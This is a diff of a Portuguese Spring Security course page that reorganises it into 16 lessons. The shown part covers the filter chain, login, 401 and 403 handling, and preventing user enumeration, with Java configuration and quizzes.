@@ -2,7 +2,7 @@
 
 Dec 20, 2026 · @Eduardo Oliveira Rodrigues Cardoso
 
-Esta fase ensina a proteger uma API: provar quem é o usuário, decidir o que ele pode fazer e blindar a aplicação contra os ataques mais comuns. São 11 tópicos com conceito, código, armadilhas, exercícios e um projeto de API com login, cadastro, recuperação de senha e perfis.
+Esta fase ensina a proteger uma API: provar quem é o usuário, decidir o que ele pode fazer e blindar a aplicação contra os ataques mais comuns. São 16 aulas com teoria, código comentado linha a linha, ataques reproduzidos e corrigidos, e um quiz ao fim de cada uma, mais uma prática guiada e um projeto de API com login, cadastro, recuperação de senha e perfis.
 
 ## Como estudar esta fase
 
@@ -10,20 +10,24 @@ Reserve de 4 a 6 semanas, com 1 a 2 horas por dia. Segurança é a área em que 
 
 ### Mapa da fase
 
-| # | Tópico | Pergunta que ele responde | Tempo sugerido |
+| # | Aula | Pergunta que responde | Tempo |
 | --- | --- | --- | --- |
-| 1 | Spring Security | Como o framework intercepta e protege requisições? | 4 a 5 dias |
-| 2 | Autenticação e autorização | Quem é você? O que você pode fazer? | 3 dias |
-| 3 | Password hashing (BCrypt) | Como guardar senhas sem poder lê-las? | 2 a 3 dias |
-| 4 | JWT | Como provar identidade sem sessão no servidor? | 4 a 5 dias |
-| 5 | OAuth 2.0 | Como delegar acesso sem entregar a senha? | 4 dias |
-| 6 | OpenID Connect | Como fazer login usando outro provedor? | 3 dias |
-| 7 | RBAC | Como organizar permissões por papéis? | 2 a 3 dias |
-| 8 | Controle de permissões | Como proteger métodos e *dados de cada dono*? | 3 dias |
-| 9 | CORS e CSRF | Quando o navegador ajuda e quando atrapalha? | 3 dias |
-| 10 | Segurança de APIs | Rate limit, headers, validação, segredos, logs | 3 a 4 dias |
-| 11 | OWASP | Quais são as falhas mais comuns e como evitá-las? | 3 a 4 dias |
-| — | Projeto integrador | API com login, cadastro, recuperação e perfis | 1 a 2 semanas |
+| 1 | Spring Security: a cadeia de filtros | Onde o framework intercepta a requisição? | 3 dias |
+| 2 | Autenticação | Como o login vira um usuário no contexto? | 3 dias |
+| 3 | Usuários no banco | Como ligo a autenticação ao meu banco? | 3 dias |
+| 4 | Senhas e BCrypt | Como guardo senha sem poder lê-la? | 2 dias |
+| 5 | JWT: anatomia e emissão | O que há dentro do token? | 3 dias |
+| 6 | Resource Server | Como valido o token em cada requisição? | 3 dias |
+| 7 | Refresh e revogação | Como mantenho a sessão sem token longo? | 3 dias |
+| 8 | OAuth 2.0 | Quem são os papéis e qual fluxo usar? | 3 dias |
+| 9 | Authorization Code + PKCE | O que cada parâmetro do fluxo protege? | 2 dias |
+| 10 | OpenID Connect | Como faço login com Google ou GitHub? | 3 dias |
+| 11 | RBAC | Como organizo papéis e permissões? | 2 dias |
+| 12 | Autorização de método e posse | Como impeço o usuário A de ler o dado de B? | 3 dias |
+| 13 | CORS | Por que o navegador bloqueia a minha chamada? | 2 dias |
+| 14 | CSRF e cookies | Quando preciso de token CSRF? | 2 dias |
+| 15 | Endurecendo a API | Rate limit, cabeçalhos, segredos, auditoria | 3 dias |
+| 16 | OWASP | Quais falhas mais aparecem, e como corrigir? | 4 dias |
 
 ### Versões (confira sempre a documentação)
 
@@ -68,234 +72,108 @@ No fim de 2026, o **Spring Boot 4.x** vem com o **Spring Security 7.x**. A maior
 
 ---
 
-## 1. Spring Security: a arquitetura
+## 1. Spring Security: a cadeia de filtros
 
-Antes de configurar qualquer coisa, entenda **onde** o Spring Security atua. Quase todo erro de configuração vem de não saber em que ponto da requisição cada peça entra.
+Adicionar uma dependência e ver a aplicação inteira exigir senha surpreende quem não conhece o mecanismo. Esta aula mostra onde o Spring Security atua e como assumir o controle.
 
-### Ao adicionar o starter, o que muda?
+:::analogia Analogia — a portaria do prédio
+A requisição é um visitante. Antes de chegar ao apartamento (o seu controller), ela passa por uma sequência de guichês: identificação, conferência de lista, registro de entrada. Cada guichê é um **filtro**. Se um deles barra, o visitante nunca chega ao apartamento — e o morador nem fica sabendo.
+:::
 
-Só de incluir `spring-boot-starter-security`, **toda a aplicação passa a exigir login**. O Boot cria um usuário `user` com senha aleatória (impressa no log de inicialização), habilita login por formulário e HTTP Basic, ativa CSRF e adiciona cabeçalhos de segurança. Isso é a **auto-configuração** da Fase 4 trabalhando: um padrão seguro, que você então substitui.
+### O que acontece ao adicionar o starter
 
-### Tudo é uma cadeia de filtros
+```xml title="pom.xml"
+<dependency>
+    <groupId>org.springframework.boot</groupId>
+    <artifactId>spring-boot-starter-security</artifactId>
+</dependency>
+```
 
-O Spring Security é, essencialmente, **uma cadeia de filtros de servlet** (`Filter`) que roda **antes** do `DispatcherServlet`. Se a requisição não passa nos filtros, **o controller nunca é chamado**.
+```text title="log da subida"
+Using generated security password: 8f3a2c10-5b7e-4a9d-bc21-7e0f4d6a1b33
 
-```text
+This generated password is for development use only. Your security configuration
+must be updated before running your application in production.
+```
+
+Sem configurar nada, você ganha: toda rota protegida, um usuário `user` com senha aleatória, login por formulário, HTTP Basic, CSRF ligado e cabeçalhos de segurança. É a auto-configuração entregando um padrão seguro, para você substituir.
+
+### A cadeia, por dentro
+
+```text title="ordem aproximada dos filtros"
 Requisição HTTP
    │
    ▼
-┌──────────────────────────────────────────┐
-│ DelegatingFilterProxy / FilterChainProxy │   ← ponto de entrada do Security
-│   escolhe UMA SecurityFilterChain        │
-│   ┌────────────────────────────────────┐ │
-│   │ SecurityContextHolderFilter        │ │  carrega o contexto de segurança
-│   │ HeaderWriterFilter                 │ │  cabeçalhos de segurança
-│   │ CorsFilter                         │ │  CORS
-│   │ CsrfFilter                         │ │  proteção CSRF
-│   │ (filtro de autenticação)           │ │  form login, Basic, Bearer JWT…
-│   │ ExceptionTranslationFilter         │ │  401 / 403
-│   │ AuthorizationFilter                │ │  regras de acesso (hasRole…)
-│   └────────────────────────────────────┘ │
-└──────────────────────────────────────────┘
-   │
-   ▼
-DispatcherServlet → Controller
+FilterChainProxy  ──escolhe UMA SecurityFilterChain──┐
+   │                                                  │
+   ├─ DisableEncodeUrlFilter                          │
+   ├─ SecurityContextHolderFilter   carrega o contexto│
+   ├─ HeaderWriterFilter            cabeçalhos        │
+   ├─ CorsFilter                    CORS (aula 13)    │
+   ├─ CsrfFilter                    CSRF (aula 14)    │
+   ├─ (filtro de autenticação)      Basic, form, JWT  │
+   ├─ AnonymousAuthenticationFilter                   │
+   ├─ ExceptionTranslationFilter    401 / 403         │
+   └─ AuthorizationFilter           regras de acesso  │
+   │                                                  │
+   ▼                                                  │
+DispatcherServlet → seu controller ───────────────────┘
 ```
 
-A ordem importa: primeiro **identifica** quem é, depois **decide** se pode. Para ver a cadeia real da sua aplicação, ative `logging.level.org.springframework.security=DEBUG`.
+:::bastidor Por que isso importa
+Uma exceção lançada **dentro da cadeia** nunca chega ao seu `@RestControllerAdvice`: ela acontece antes do `DispatcherServlet`. É por isso que padronizar 401 e 403 exige configuração própria (aula 2).
+:::
 
-### As peças centrais
+### A configuração moderna
 
-| Peça | Papel |
-| --- | --- |
-| `SecurityFilterChain` | Define **quais filtros** e **quais regras** valem para um conjunto de rotas |
-| `Authentication` | Representa a identidade: *principal* (quem), *credentials* (prova), *authorities* (permissões) |
-| `AuthenticationManager` | Recebe uma `Authentication` não confiável e devolve uma confiável (ou lança exceção) |
-| `AuthenticationProvider` | Sabe validar **um tipo** de credencial (senha, JWT, etc.) |
-| `UserDetailsService` | Carrega o usuário (de banco, LDAP…) pelo nome de login |
-| `UserDetails` | Contrato do usuário: login, hash da senha, papéis, conta ativa/bloqueada |
-| `PasswordEncoder` | Gera e confere hashes de senha |
-| `SecurityContext` / `SecurityContextHolder` | Guarda o `Authentication` **da requisição atual** (por thread) |
-| `GrantedAuthority` | Uma permissão (`ROLE_ADMIN`, `pedido:ler`) |
-
-### Fluxo de um login por usuário e senha
-
-```text
-1. Filtro lê usuário+senha da requisição
-2. Cria UsernamePasswordAuthenticationToken (NÃO autenticado)
-3. AuthenticationManager (ProviderManager) pergunta aos AuthenticationProviders
-4. DaoAuthenticationProvider:
-     a. UserDetailsService.loadUserByUsername(login)  → UserDetails
-     b. PasswordEncoder.matches(senhaDigitada, hashDoBanco)
-5. Sucesso → novo Authentication AUTENTICADO, com authorities
-6. Guardado no SecurityContextHolder → o resto da requisição "sabe" quem é
-```
-
-### Configuração mínima moderna
-
-```java
+```java title="src/main/java/br/com/loja/config/SecurityConfig.java"
 @Configuration
 @EnableWebSecurity
-class SecurityConfig {
+@EnableMethodSecurity                                   // habilita @PreAuthorize (aula 12)
+public class SecurityConfig {
 
     @Bean
-    SecurityFilterChain filterChain(HttpSecurity http) throws Exception {
-        http
-            .authorizeHttpRequests(auth -> auth
-                .requestMatchers("/api/publico/**").permitAll()
-                .requestMatchers("/actuator/health/**").permitAll()
-                .anyRequest().authenticated())
-            .httpBasic(Customizer.withDefaults())
-            .csrf(csrf -> csrf.disable());   // ATENÇÃO: só se a API não usa cookies (tópico 9)
-
-        return http.build();
-    }
-}
-```
-
-Pontos de atenção:
-
-- **A ordem das regras importa**: vale a **primeira que casar**. Coloque as específicas antes das genéricas e termine com `anyRequest()`.
-- **Negar por padrão**: termine com `.anyRequest().authenticated()` (ou `denyAll()`), nunca com `permitAll()`.
-- A DSL de lambdas é o padrão atual. O estilo antigo com `.and()` encadeado foi removido nas versões recentes.
-
-### Mais de uma cadeia de filtros
-
-Você pode ter cadeias diferentes para rotas diferentes, por exemplo, uma para a API (sem estado, JWT) e outra para uma área administrativa (com sessão):
-
-```java
-@Bean @Order(1)
-SecurityFilterChain apiChain(HttpSecurity http) throws Exception {
-    http.securityMatcher("/api/**")
-        .authorizeHttpRequests(a -> a.anyRequest().authenticated())
-        .sessionManagement(s -> s.sessionCreationPolicy(SessionCreationPolicy.STATELESS))
-        .oauth2ResourceServer(o -> o.jwt(Customizer.withDefaults()));
-    return http.build();
-}
-
-@Bean @Order(2)
-SecurityFilterChain webChain(HttpSecurity http) throws Exception {
-    http.authorizeHttpRequests(a -> a.anyRequest().authenticated())
-        .formLogin(Customizer.withDefaults());
-    return http.build();
-}
-```
-
-A primeira cadeia cujo `securityMatcher` casa com a requisição **é a única usada**. Por isso a ordem (`@Order`) é crítica.
-
-### Sessão: com estado ou sem estado
-
-| Modelo | Como funciona | Quando usar |
-| --- | --- | --- |
-| **Com estado** (sessão) | Servidor guarda a sessão; navegador envia o cookie `JSESSIONID` | Aplicações web tradicionais (HTML renderizado no servidor) |
-| **Sem estado** (stateless) | Cada requisição carrega seu token (JWT); o servidor não guarda nada | APIs REST consumidas por SPA, mobile e outros serviços |
-
-Para APIs usaremos `STATELESS`. Isso escala melhor (qualquer instância atende qualquer requisição), mas muda como pensamos em logout e revogação (tópico 4).
-
-### Lendo o usuário autenticado
-
-```java
-@GetMapping("/api/eu")
-Map<String, Object> eu(Authentication auth) {          // injetado pelo Spring MVC
-    return Map.of(
-        "nome", auth.getName(),
-        "papeis", auth.getAuthorities().stream().map(GrantedAuthority::getAuthority).toList());
-}
-
-@GetMapping("/api/perfil")
-String perfil(@AuthenticationPrincipal UserDetails usuario) {
-    return usuario.getUsername();
-}
-```
-
-Fora de controllers, use `SecurityContextHolder.getContext().getAuthentication()`. Cuidado: o contexto fica **preso à thread**; em `@Async` ou `CompletableFuture` ele **não é propagado** sozinho (use `DelegatingSecurityContextExecutor` ou equivalente).
-
-### Mais exemplos na prática
-
-#### Uma configuração de API, comentada linha a linha
-
-```java
-@Configuration
-@EnableWebSecurity
-@EnableMethodSecurity                       // habilita @PreAuthorize (tópico 8)
-class SecurityConfig {
-
-    @Bean
-    SecurityFilterChain api(HttpSecurity http, JwtAuthenticationConverter conversor) throws Exception {
+    SecurityFilterChain api(HttpSecurity http) throws Exception {
         return http
-            .securityMatcher("/api/**")                       // esta cadeia só vale para /api/**
-            .csrf(AbstractHttpConfigurer::disable)            // API Bearer, sem cookies (tópico 9)
-            .cors(Customizer.withDefaults())                  // usa o bean CorsConfigurationSource
+            .securityMatcher("/api/**")                 // ① esta cadeia só vale para /api/**
+            .csrf(AbstractHttpConfigurer::disable)      // ② API Bearer, sem cookies (aula 14)
+            .cors(Customizer.withDefaults())            // ③ usa o bean CorsConfigurationSource
             .sessionManagement(s -> s.sessionCreationPolicy(SessionCreationPolicy.STATELESS))
             .authorizeHttpRequests(a -> a
                 .requestMatchers(HttpMethod.POST, "/api/auth/login", "/api/auth/cadastro").permitAll()
-                .requestMatchers(HttpMethod.GET,  "/api/publico/**").permitAll()
+                .requestMatchers(HttpMethod.GET, "/api/publico/**").permitAll()
                 .requestMatchers("/api/admin/**").hasRole("ADMIN")
-                .anyRequest().authenticated())                // nada escapa
-            .oauth2ResourceServer(o -> o.jwt(j -> j.jwtAuthenticationConverter(conversor)))
-            .exceptionHandling(e -> e
-                .authenticationEntryPoint(this::naoAutenticado)
-                .accessDeniedHandler(this::acessoNegado))
-            .headers(h -> h.frameOptions(FrameOptionsConfig::deny))
+                .anyRequest().authenticated())          // ④ negar por padrão
+            .httpBasic(Customizer.withDefaults())
             .build();
     }
-
-    private void naoAutenticado(HttpServletRequest req, HttpServletResponse res, AuthenticationException ex)
-            throws IOException { escrever(res, 401, "Não autenticado", req.getRequestURI()); }
-
-    private void acessoNegado(HttpServletRequest req, HttpServletResponse res, AccessDeniedException ex)
-            throws IOException { escrever(res, 403, "Acesso negado", req.getRequestURI()); }
-
-    private void escrever(HttpServletResponse res, int status, String titulo, String caminho)
-            throws IOException {
-        res.setStatus(status);
-        res.setContentType(MediaType.APPLICATION_PROBLEM_JSON_VALUE);
-        res.setCharacterEncoding(StandardCharsets.UTF_8.name());
-        res.getWriter().write("""
-            {"type":"about:blank","title":"%s","status":%d,"instance":"%s"}"""
-            .formatted(titulo, status, caminho));
-    }
 }
 ```
 
-#### Vendo a cadeia de filtros de verdade
-
-```yaml
-logging:
-  level:
-    org.springframework.security: DEBUG
-    org.springframework.security.web.FilterChainProxy: TRACE
+```anotacao
+10: sem securityMatcher, a cadeia vale para tudo. Com ele, você separa API de painel.
+11: desabilitar CSRF é correto em API sem cookies — e perigoso em qualquer outro caso.
+13: STATELESS significa que o servidor não guarda sessão: cada requisição carrega sua credencial.
+15-18: a ordem importa. Vale a PRIMEIRA regra que casar, então as específicas vêm antes.
+19: `anyRequest().authenticated()` fecha a porta. Terminar com permitAll() é o erro clássico.
 ```
 
-```text
-Securing GET /api/pedidos/1
-Invoking DisableEncodeUrlFilter (1/12)
-Invoking WebAsyncManagerIntegrationFilter (2/12)
-Invoking SecurityContextHolderFilter (3/12)
-Invoking HeaderWriterFilter (4/12)
-Invoking CorsFilter (5/12)
-Invoking BearerTokenAuthenticationFilter (6/12)
-Invoking AnonymousAuthenticationFilter (9/12)
-Invoking ExceptionTranslationFilter (11/12)
-Invoking AuthorizationFilter (12/12)
-Secured GET /api/pedidos/1
-```
+### As peças
 
-```java
-@Component
-class ListaFiltros implements ApplicationRunner {
-    private final FilterChainProxy proxy;
-    ListaFiltros(FilterChainProxy proxy) { this.proxy = proxy; }
-    @Override public void run(ApplicationArguments args) {
-        proxy.getFilterChains().forEach(c ->
-            c.getFilters().forEach(f -> System.out.println(f.getClass().getSimpleName())));
-    }
-}
-```
+| Peça | Papel |
+| --- | --- |
+| `SecurityFilterChain` | Quais filtros e quais regras valem para um conjunto de rotas |
+| `Authentication` | A identidade: *principal*, *credentials*, *authorities* |
+| `AuthenticationManager` | Recebe uma autenticação não confiável e devolve uma confiável |
+| `AuthenticationProvider` | Sabe validar **um tipo** de credencial |
+| `UserDetailsService` | Carrega o usuário pelo login |
+| `PasswordEncoder` | Gera e confere hashes |
+| `SecurityContextHolder` | Guarda a autenticação **da requisição atual** |
+| `GrantedAuthority` | Uma permissão (`ROLE_ADMIN`, `pedido:ler`) |
 
-#### Duas cadeias: API sem estado e painel com formulário
+### Mais de uma cadeia
 
-```java
+```java title="src/main/java/br/com/loja/config/SecurityConfig.java"
 @Bean @Order(1)
 SecurityFilterChain apiChain(HttpSecurity http) throws Exception {
     http.securityMatcher("/api/**")
@@ -310,163 +188,356 @@ SecurityFilterChain apiChain(HttpSecurity http) throws Exception {
 SecurityFilterChain painelChain(HttpSecurity http) throws Exception {
     http.securityMatcher("/painel/**")
         .authorizeHttpRequests(a -> a
-            .requestMatchers("/painel/login", "/css/**", "/js/**").permitAll()
+            .requestMatchers("/painel/login", "/css/**").permitAll()
             .anyRequest().hasRole("ADMIN"))
         .formLogin(f -> f.loginPage("/painel/login").defaultSuccessUrl("/painel", true))
-        .logout(l -> l.logoutUrl("/painel/logout").logoutSuccessUrl("/painel/login?saiu"))
-        .rememberMe(r -> r.tokenValiditySeconds(604800).key("${app.remember.key}"));
+        .logout(l -> l.logoutUrl("/painel/logout").logoutSuccessUrl("/painel/login?saiu"));
     return http.build();
 }
 
 @Bean @Order(3)
 SecurityFilterChain restoChain(HttpSecurity http) throws Exception {
-    http.authorizeHttpRequests(a -> a.anyRequest().denyAll());   // tudo que sobrou é negado
+    http.authorizeHttpRequests(a -> a.anyRequest().denyAll());     // tudo que sobrou é negado
     return http.build();
 }
 ```
 
-#### Liberando recursos estáticos sem passar pela cadeia
+:::aviso A primeira cadeia que casar é a única usada
+Não há acúmulo entre cadeias. Se `/api/relatorio` cai na primeira, as regras da segunda não se aplicam. Ordem (`@Order`) é parte da configuração de segurança.
+:::
 
-```java
+### Vendo a cadeia real
+
+```yaml title="src/main/resources/application.yml"
+logging:
+  level:
+    org.springframework.security: DEBUG
+    org.springframework.security.web.FilterChainProxy: TRACE
+```
+
+```text title="log de uma requisição"
+Securing GET /api/pedidos/1
+Invoking SecurityContextHolderFilter (3/12)
+Invoking CorsFilter (5/12)
+Invoking BearerTokenAuthenticationFilter (6/12)
+Invoking AuthorizationFilter (12/12)
+Secured GET /api/pedidos/1
+```
+
+### Recursos estáticos
+
+```java title="src/main/java/br/com/loja/config/SecurityConfig.java"
 @Bean
 WebSecurityCustomizer ignorarEstaticos() {
     return web -> web.ignoring().requestMatchers("/favicon.ico", "/img/**", "/css/**");
 }
 ```
 
-Cuidado: o que é ignorado **não recebe nenhum filtro de segurança**, nem cabeçalhos de proteção. Para conteúdo que não é estático, use `permitAll()` em vez de `ignoring()`.
+:::erro `ignoring()` remove **toda** a segurança
+O que é ignorado não passa por filtro nenhum — nem pelos cabeçalhos de proteção. Use só para arquivos realmente estáticos. Para o resto, `permitAll()`.
+:::
 
-#### Usuários em memória, só para começar
+:::mapa Mapa mental
+Spring Security é uma **cadeia de filtros** antes do `DispatcherServlet`.
+Primeiro identifica (autenticação), depois decide (autorização).
+Configuração por `SecurityFilterChain` com DSL de lambdas, terminando sempre em `authenticated()` ou `denyAll()`.
+Erro na cadeia não passa pelo advice: 401 e 403 precisam de tratamento próprio.
+:::
 
-```java
-@Bean
-UserDetailsService usuariosDeTeste(PasswordEncoder encoder) {
-    UserDetails user = User.withUsername("ana")
-        .password(encoder.encode("senha-de-teste-1"))
-        .roles("USER").build();
-    UserDetails admin = User.withUsername("root")
-        .password(encoder.encode("senha-de-teste-2"))
-        .roles("ADMIN", "USER").build();
-    return new InMemoryUserDetailsManager(user, admin);
+```quiz
+P: Por que uma exceção lançada em um filtro de segurança não chega ao `@RestControllerAdvice`?
++ Porque os filtros rodam antes do `DispatcherServlet`, que é onde o tratamento de exceções do MVC começa
+- Porque o advice só trata `RuntimeException`
+- Porque falta `@Order` no advice
+- Porque o Spring Security desativa o advice
+> Daí a existência de `AuthenticationEntryPoint` e `AccessDeniedHandler`.
+
+P: O que acontece quando duas `SecurityFilterChain` casam com a mesma requisição?
++ Só a primeira, pela ordem de `@Order`, é aplicada
+- As regras das duas se somam
+- A aplicação não sobe
+- Vale a mais restritiva
+> Por isso a cadeia mais específica precisa vir antes da genérica.
+
+P: Qual é o problema de terminar `authorizeHttpRequests` com `.anyRequest().permitAll()`?
++ Qualquer rota nova nasce pública, inclusive por engano
+- Nenhum, desde que as rotas anteriores estejam protegidas
+- Impede o uso de `@PreAuthorize`
+- Desativa o CSRF
+> Negar por padrão faz a rota esquecida falhar de forma visível, em vez de ficar aberta.
+
+P: Qual é a diferença entre `web.ignoring()` e `permitAll()`?
++ `ignoring()` tira a rota da cadeia inteira; `permitAll()` a mantém, apenas sem exigir autenticação
+- Nenhuma
+- `permitAll()` é mais rápido
+- `ignoring()` só funciona para imagens
+> Com `ignoring()`, nem os cabeçalhos de segurança são aplicados àquela resposta.
+```
+
+---
+
+## 2. Autenticação: do login ao contexto de segurança
+
+Autenticar é responder "quem é você?". Esta aula segue o caminho completo de um login e padroniza as respostas de erro.
+
+### Autenticação × autorização
+
+| Conceito | Pergunta | Falha com |
+| --- | --- | --- |
+| **Autenticação** (*authN*) | Quem é você? | **401 Unauthorized** |
+| **Autorização** (*authZ*) | O que você pode fazer? | **403 Forbidden** |
+
+:::aviso Os nomes dos status enganam
+`401 Unauthorized` significa, na prática, "não autenticado". `403 Forbidden` significa "autenticado, mas sem permissão". Devolver 403 para quem não enviou credencial confunde o cliente.
+:::
+
+### O fluxo de um login por senha
+
+:::fluxo Do JSON ao contexto
+Filtro | lê a credencial
+Token | não autenticado
+Manager | consulta providers
+Provider | carrega e confere
+Authentication | autenticado
+Contexto | disponível na thread
+:::
+
+```text
+1. Filtro lê usuário e senha
+2. Cria UsernamePasswordAuthenticationToken (NÃO autenticado)
+3. AuthenticationManager (ProviderManager) pergunta aos AuthenticationProviders
+4. DaoAuthenticationProvider:
+     a. UserDetailsService.loadUserByUsername(login) → UserDetails
+     b. PasswordEncoder.matches(senhaDigitada, hashDoBanco)
+5. Sucesso → Authentication AUTENTICADO, com authorities
+6. Guardado no SecurityContextHolder
+```
+
+### Login por endpoint, com JSON
+
+```java title="src/main/java/br/com/loja/auth/LoginRequest.java"
+public record LoginRequest(@NotBlank @Email String email,
+                           @NotBlank String senha) {
+
+    @Override
+    public String toString() {                      // ① nunca deixe a senha chegar ao log
+        return "LoginRequest[email=%s, senha=***]".formatted(email);
+    }
 }
 ```
 
-Isso é para **estudo e teste**. Em qualquer ambiente real, carregue do banco (tópico 2) e nunca deixe senhas no código.
+```java title="src/main/java/br/com/loja/auth/AuthController.java"
+@RestController
+@RequestMapping("/api/auth")
+public class AuthController {
 
-#### Lendo o usuário autenticado em qualquer lugar
+    private final AuthenticationManager authManager;
+    private final TokenService tokens;
 
-```java
+    public AuthController(AuthenticationManager authManager, TokenService tokens) {
+        this.authManager = authManager;
+        this.tokens = tokens;
+    }
+
+    @PostMapping("/login")
+    public TokenResposta login(@Valid @RequestBody LoginRequest req) {
+        Authentication auth = authManager.authenticate(
+            UsernamePasswordAuthenticationToken.unauthenticated(req.email(), req.senha()));
+
+        return tokens.emitir((UsuarioAutenticado) auth.getPrincipal());    // aula 5
+    }
+}
+```
+
+```java title="src/main/java/br/com/loja/config/SecurityConfig.java"
+@Bean
+AuthenticationManager authenticationManager(AuthenticationConfiguration cfg) throws Exception {
+    return cfg.getAuthenticationManager();
+}
+```
+
+### Padronizando 401 e 403
+
+```java title="src/main/java/br/com/loja/config/SecurityConfig.java"
+http.exceptionHandling(e -> e
+    .authenticationEntryPoint((req, res, ex) -> problema(res, 401, "Não autenticado", req))
+    .accessDeniedHandler((req, res, ex) -> problema(res, 403, "Acesso negado", req)));
+```
+
+```java title="src/main/java/br/com/loja/config/SecurityConfig.java"
+private static void problema(HttpServletResponse res, int status, String titulo,
+                             HttpServletRequest req) throws IOException {
+    res.setStatus(status);
+    res.setContentType(MediaType.APPLICATION_PROBLEM_JSON_VALUE);
+    res.setCharacterEncoding(StandardCharsets.UTF_8.name());
+    res.getWriter().write("""
+        {"type":"about:blank","title":"%s","status":%d,"instance":"%s"}"""
+        .formatted(titulo, status, req.getRequestURI()));
+}
+```
+
+```java title="src/main/java/br/com/loja/erro/SegurancaExceptionHandler.java"
+@RestControllerAdvice
+class SegurancaExceptionHandler {
+
+    @ExceptionHandler(AuthenticationException.class)
+    ProblemDetail naoAutenticado(AuthenticationException ex) {
+        ProblemDetail pd = ProblemDetail.forStatusAndDetail(
+            HttpStatus.UNAUTHORIZED, "Credenciais inválidas");    // ① mensagem ÚNICA
+        pd.setTitle("Não autenticado");
+        return pd;
+    }
+}
+```
+
+:::erro Mensagens diferentes permitem enumerar usuários
+"E-mail não cadastrado" e "senha incorreta" entregam ao atacante a lista de quem tem conta. A resposta precisa ser **idêntica** nos dois casos — inclusive no tempo de resposta, idealmente.
+:::
+
+### Lendo o usuário autenticado
+
+```java title="src/main/java/br/com/loja/usuario/EuController.java"
 @GetMapping("/api/eu")
 Map<String, Object> eu(Authentication auth,
-                       @AuthenticationPrincipal Jwt jwt,
-                       @CurrentSecurityContext(expression = "authentication.name") String nome) {
-    return Map.of("nome", nome, "sub", jwt.getSubject(),
-                  "authorities", auth.getAuthorities().toString());
+                       @AuthenticationPrincipal UsuarioAutenticado usuario) {
+    return Map.of(
+        "id", usuario.getId(),
+        "email", auth.getName(),
+        "papeis", auth.getAuthorities().stream().map(GrantedAuthority::getAuthority).toList());
 }
 ```
 
-```java
+```java title="src/main/java/br/com/loja/comum/ContextoUsuario.java"
 @Service
-class ContextoUsuario {
-    String loginAtual() {
+public class ContextoUsuario {
+
+    public UsuarioAutenticado atual() {
         Authentication a = SecurityContextHolder.getContext().getAuthentication();
         if (a == null || !a.isAuthenticated() || a instanceof AnonymousAuthenticationToken) {
             throw new IllegalStateException("sem usuário autenticado");
         }
-        return a.getName();
+        return (UsuarioAutenticado) a.getPrincipal();
     }
 }
 ```
 
-```java
-// propagando o contexto para outra thread (@Async não leva o SecurityContext sozinho)
-@Bean
-Executor executorComSeguranca() {
-    var ex = new ThreadPoolTaskExecutor();
-    ex.initialize();
-    return new DelegatingSecurityContextExecutor(ex);
+:::aviso O contexto é preso à thread
+Em `@Async` ou `CompletableFuture`, o `SecurityContext` **não** é propagado sozinho. Use `DelegatingSecurityContextExecutor` (Fase 4, aula 15).
+:::
+
+### Eventos de autenticação
+
+```java title="src/main/java/br/com/loja/auth/TentativasDeLogin.java"
+@Component
+class TentativasDeLogin {
+
+    private static final Logger log = LoggerFactory.getLogger(TentativasDeLogin.class);
+    private final UsuarioRepository repo;
+
+    @EventListener
+    @Transactional
+    public void falhou(AuthenticationFailureBadCredentialsException e) {
+        String email = String.valueOf(e.getAuthentication().getName());
+        repo.findByEmailIgnoreCase(email).ifPresent(u -> {
+            u.registrarFalha();
+            if (u.getFalhasLogin() >= 10) u.bloquearPor(Duration.ofMinutes(15));
+        });
+        log.warn("falha de login email={}", mascarar(email));          // ① e-mail mascarado
+    }
+
+    @EventListener
+    @Transactional
+    public void sucesso(AuthenticationSuccessEvent e) {
+        repo.findByEmailIgnoreCase(e.getAuthentication().getName()).ifPresent(Usuario::zerarFalhas);
+    }
+
+    private String mascarar(String email) {
+        int at = email.indexOf('@');
+        return at <= 1 ? "***" : email.charAt(0) + "***" + email.substring(at);
+    }
 }
 ```
 
-#### Testando a cadeia
+:::mapa Mapa mental
+401 é "não sei quem é você"; 403 é "sei, e você não pode".
+O caminho é: filtro → token não autenticado → manager → provider → `UserDetailsService` + `PasswordEncoder` → contexto.
+Mensagem de falha **única**, sempre.
+Erros da cadeia precisam de `AuthenticationEntryPoint` e `AccessDeniedHandler`.
+O contexto vive na thread: cuidado com código assíncrono.
+:::
 
-```java
-@WebMvcTest(PedidoController.class)
-class SecurityIT {
+```quiz
+P: Um cliente envia um token expirado. Qual status é o correto?
++ 401, porque a identidade não pôde ser estabelecida
+- 403, porque o acesso foi negado
+- 400, porque o token está malformado
+- 419
+> 403 é para quem está autenticado e não tem permissão. Token inválido ou expirado é falha de autenticação.
 
-    @Autowired MockMvc mvc;
+P: Por que o `record LoginRequest` sobrescreve `toString()`?
++ Porque o `toString` padrão de um record imprime todos os campos, incluindo a senha, e ele pode parar no log
+- Para melhorar o desempenho da serialização
+- Porque o Jackson exige
+- Para validar o formato do e-mail
+> Senha em log é um incidente de segurança, mesmo em log de desenvolvimento.
 
-    @Test void semCredencialDa401() throws Exception {
-        mvc.perform(get("/api/pedidos")).andExpect(status().isUnauthorized());
-    }
+P: Por que login com e-mail inexistente e com senha errada devem responder exatamente igual?
++ Para impedir a enumeração de usuários cadastrados
+- Para simplificar o código
+- Porque o Spring não distingue os dois casos
+- Para melhorar a experiência do usuário
+> O Spring já ajuda: por padrão, `UsernameNotFoundException` é convertida em `BadCredentialsException`.
 
-    @Test @WithMockUser(username = "ana", roles = "USER")
-    void usuarioComumNaoEntraNoAdmin() throws Exception {
-        mvc.perform(get("/api/admin/usuarios")).andExpect(status().isForbidden());
-    }
-
-    @Test void comJwtDeAdminEntra() throws Exception {
-        mvc.perform(get("/api/admin/usuarios")
-                .with(jwt().authorities(new SimpleGrantedAuthority("ROLE_ADMIN"))))
-           .andExpect(status().isOk());
-    }
-
-    @Test void publicoAbreSemToken() throws Exception {
-        mvc.perform(get("/api/publico/catalogo")).andExpect(status().isOk());
-    }
-}
+P: O que acontece com o `SecurityContext` dentro de um método `@Async`?
++ Não é propagado por padrão: a nova thread não enxerga o usuário autenticado
+- É copiado automaticamente
+- É propagado apenas se o método for `@Transactional`
+- A chamada falha com exceção
+> `DelegatingSecurityContextExecutor` resolve, embrulhando o executor.
 ```
 
 ---
 
-### Erros comuns
+## 3. Usuários no banco com `UserDetailsService`
 
-- **Desabilitar o CSRF "porque deu erro 403"** sem entender o motivo (tópico 9).
-- **Rota pública esquecida** depois de `permitAll()` amplo demais (`"/**"`).
-- Misturar `ROLE_` no lugar errado: `hasRole("ADMIN")` espera a authority `ROLE_ADMIN`; `hasAuthority("ADMIN")` espera exatamente `ADMIN` (tópico 7).
-- Confiar **só** em esconder botões no front: o back-end tem que impor a regra.
